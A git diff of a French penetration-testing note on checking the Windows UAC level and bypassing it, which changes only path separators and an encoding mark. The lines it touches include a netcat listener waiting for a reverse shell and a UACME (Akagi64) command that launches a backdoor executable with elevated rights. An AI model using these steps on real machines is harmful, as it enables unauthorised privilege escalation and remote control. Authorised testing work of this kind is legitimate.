@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Vérifier le niveau UAC et tester un contournement dans un environnement
   Windows autorisé.
@@ -14,7 +14,7 @@ L'UAC limite l'élévation automatique des actions administratives. Un contourne
 ## Vérification du niveau UAC
 
 ```powershell
-(Get-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System").ConsentPromptBehaviorAdmin
+(Get-ItemProperty -Path "HKLM:/SOFTWARE/Microsoft/Windows/CurrentVersion/Policies/System").ConsentPromptBehaviorAdmin
 ```
 
 Valeurs utiles:
@@ -45,7 +45,7 @@ rlwrap nc -nlvp 1234
 {% embed url="https://github.com/hfiref0x/UACME" %}
 
 ```powershell
-.\Akagi64.exe 23 C:\Temp\backdoor.exe
+./Akagi64.exe 23 C:/Temp/backdoor.exe
 ```
 
 <figure><img src="../../.gitbook/assets/image (611).png" alt=""><figcaption></figcaption></figure>
